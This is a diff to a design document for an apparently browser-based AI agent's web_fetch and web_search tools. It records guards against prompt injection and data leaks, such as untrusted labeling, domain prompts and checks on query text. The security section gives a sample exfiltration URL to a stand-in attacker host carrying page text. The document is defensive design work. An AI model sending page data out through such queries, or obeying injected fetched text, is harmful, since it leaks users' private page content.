@@ -271,8 +271,8 @@ Data from MAIN crosses back structured-cloned and is treated as untrusted page d
 | **`dom_diff(markA, markB)`** | structural diff between two snapshots | before/after checks for tweaks |
 | **`fixture.save(name, source)`** | saves a network response, state snapshot or DOM fragment into `fixtures/` | feeds tests and healing |
 | **`docs.search(query)`** | relevant SDK sections and cookbook recipes | keeps the prompt small as the SDK grows |
-| **`web_fetch(url)`** | readable text of a public page or a JSON/text response, masked and truncated; GET only, no cookies (`credentials: "omit"`) | for API docs, OpenAPI specs, library docs, and sampling an external API before using it in `net`. Function tool run by the offscreen document: SIWC allows no hosted tools (SPEC §4.3) |
-| **`web_search(query)`** | titles, URLs, snippets | **deferred (§13.1)** |
+| **`web_fetch(url)`** | readable text of a public page or a JSON/text response, masked and truncated; GET only, no cookies (`credentials: "omit"`) | for API docs, OpenAPI specs, library docs, and sampling an external API before using it in `net`. Function tool run by the offscreen document (SPEC §4.3) |
+| **`web_search(query)`** | a short write-up and source URLs, labeled untrusted | for finding public APIs and docs; builds and refines only (§13.1) |
 | **`request_capability(tier, reason, missing?)`** | pauses the job and shows the person an approval card; returns approved / declined | the only way to get tier 2–3; `missing` is logged as the runtime backlog |
 | `ask` | as today | for genuinely two-way choices |
 
@@ -359,7 +359,7 @@ When something drifts, it triggers the same debounced auto-repair (§11), still 
 - **Build-time web access** adds two risks: more prompt-injection surface, and a way out for data (a GET to `https://evil.example/?d=<page text>`). Guards, in the `beforeToolCall` gate:
   - **Fetched text is untrusted data**, labeled and masked like page snapshots.
   - **Domains:** known documentation hosts (MDN, GitHub, npm/unpkg, Stack Overflow, the tweak's own sites, origins already in `connects`) pass. Any other domain asks the person once per job ("Riff wants to read api.camelcamelcamel.com").
-  - **Query strings and paths are checked** against the job's page snapshots. A URL carrying a long run of page-derived text is refused.
+  - **Query strings and paths are checked** against what the page tools returned in the job. A worded query value repeating 40 or more characters of it is refused, as is any value over 120 characters. Shorter phrases pass, so the agent can sample an API with a title.
   - **No cookies, GET only**, response size capped.
   - **Off during unattended repairs** unless the domain is already in `connects`, since nobody is there to answer a domain prompt.
 
@@ -423,16 +423,17 @@ Isolated worlds per tweak, the test tab's network guard and input gate, tokens o
 
 ## 13. Deferred
 
-These two are decided but not part of the M4–M9 build.
+These were decided but not part of the M4–M9 build. §13.1 has since been built.
 
-### 13.1 Build-time web search
-- **What:** a `web_search(query)` agent tool returning titles, URLs and snippets.
-- **Why deferred:** SIWC allows no hosted tools (SPEC §4.3), and Riff has no servers. Search needs a search API key the person adds in settings (for example Brave or Tavily). Until then, the agent uses `web_fetch` on URLs it knows.
-- **When built:**
-  - It is a function tool run by the offscreen document.
-  - Results are untrusted data, under the same `beforeToolCall` guards as `web_fetch` (§9.1).
-  - Query text is checked against page snapshots, so a query can't carry page data out.
-  - It is off during unattended repairs.
+### 13.1 Build-time web search (built 2026-11-21)
+- **What:** a `web_search(query)` agent tool (`src/agent/web-search.ts`) returning a short write-up and source URLs.
+- **How:** SIWC accepts OpenAI's hosted `web_search` (SPEC §4.3), so it needs no key and no Riff server. It is a function tool run by the offscreen document. It makes a separate Responses request (`searchWeb`) holding fixed instructions and the query, never the conversation or page content.
+- **Guards:**
+  - Results are labeled untrusted.
+  - Queries are refused when they repeat 40 or more characters of anything the page tools returned in the job, or hold an email, phone number, token-like string or URL with parameters. Short facts can still get through, so the prompt also asks for general terms.
+  - It is absent from unattended repairs.
+  - 30 searches per job, only to stop a runaway loop: one measured search used about 15,000 tokens of the person's allowance and 21 seconds. Independent searches run in parallel.
+- **When refused** (workspace policy): the tool says so and stays off for the job; the agent uses `web_fetch` on URLs it knows. A keyless service such as Firecrawl was considered as a fallback and left out until refusals are seen in practice.
 
 ### 13.2 JSX components for app-sized UI
 - **What:** tweaks may write `.jsx` files with function components and hooks, for boards, dashboards, settings panels and tweak pages.
